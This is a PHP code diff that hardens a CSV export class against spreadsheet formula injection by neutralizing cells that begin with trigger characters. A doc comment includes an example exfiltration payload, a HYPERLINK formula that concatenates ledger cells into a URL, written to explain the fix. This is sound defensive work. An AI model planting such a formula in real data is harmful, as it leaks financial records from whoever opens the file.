@@ -2,6 +2,7 @@
 
 namespace App\Support;
 
+use RuntimeException;
 use Symfony\Component\HttpFoundation\StreamedResponse;
 
 /**
@@ -15,6 +16,13 @@ use Symfony\Component\HttpFoundation\StreamedResponse;
 final class Csv
 {
     /**
+     * Characters that make a spreadsheet treat a cell as a formula rather
+     * than as text, including the tab and carriage return that Excel strips
+     * before deciding.
+     */
+    private const FORMULA_TRIGGERS = ['=', '+', '-', '@', "\t", "\r"];
+
+    /**
      * @param  list<string>  $headers
      * @param  iterable<array<int, string|int|float|null>>  $rows
      */
@@ -23,20 +31,51 @@ final class Csv
         return response()->streamDownload(function () use ($headers, $rows): void {
             $handle = fopen('php://output', 'w');
 
-            // Excel assumes the system's legacy encoding unless a UTF-8 byte
-            // order mark says otherwise, which mangles peso signs and any
-            // non-ASCII payee name.
-            fwrite($handle, "\xEF\xBB\xBF");
-
-            fputcsv($handle, $headers, ',', '"', '');
-
-            foreach ($rows as $row) {
-                fputcsv($handle, $row, ',', '"', '');
+            if ($handle === false) {
+                throw new RuntimeException('Unable to open the output stream for CSV export.');
             }
 
-            fclose($handle);
+            try {
+                // Excel assumes the system's legacy encoding unless a UTF-8
+                // byte order mark says otherwise, which mangles peso signs and
+                // any non-ASCII payee name.
+                fwrite($handle, "\xEF\xBB\xBF");
+
+                fputcsv($handle, $headers, ',', '"', '');
+
+                foreach ($rows as $row) {
+                    fputcsv($handle, array_map(self::neutralize(...), $row), ',', '"', '');
+                }
+            } finally {
+                fclose($handle);
+            }
         }, $filename, [
             'Content-Type' => 'text/csv; charset=UTF-8',
         ]);
+    }
+
+    /**
+     * Defuse spreadsheet formula injection.
+     *
+     * Particulars and payee names are free text, and a field beginning with
+     * "=", "+", "-", "@", a tab, or a carriage return is evaluated as a live
+     * formula when the file is opened — so `=HYPERLINK("http://…"&A1,"x")`
+     * saved as a JEV particulars would exfiltrate the surrounding ledger from
+     * whoever opens the export. CSV quoting does not help: it is stripped
+     * before the spreadsheet decides what the cell means.
+     *
+     * Numeric values are left alone. Prefixing them would turn every negative
+     * amount into text and break the arithmetic the export exists to support,
+     * and a number cannot be a formula.
+     */
+    private static function neutralize(string|int|float|null $value): string|int|float|null
+    {
+        if (! is_string($value) || $value === '' || is_numeric($value)) {
+            return $value;
+        }
+
+        return in_array($value[0], self::FORMULA_TRIGGERS, true)
+            ? "'".$value
+            : $value;
     }
 }
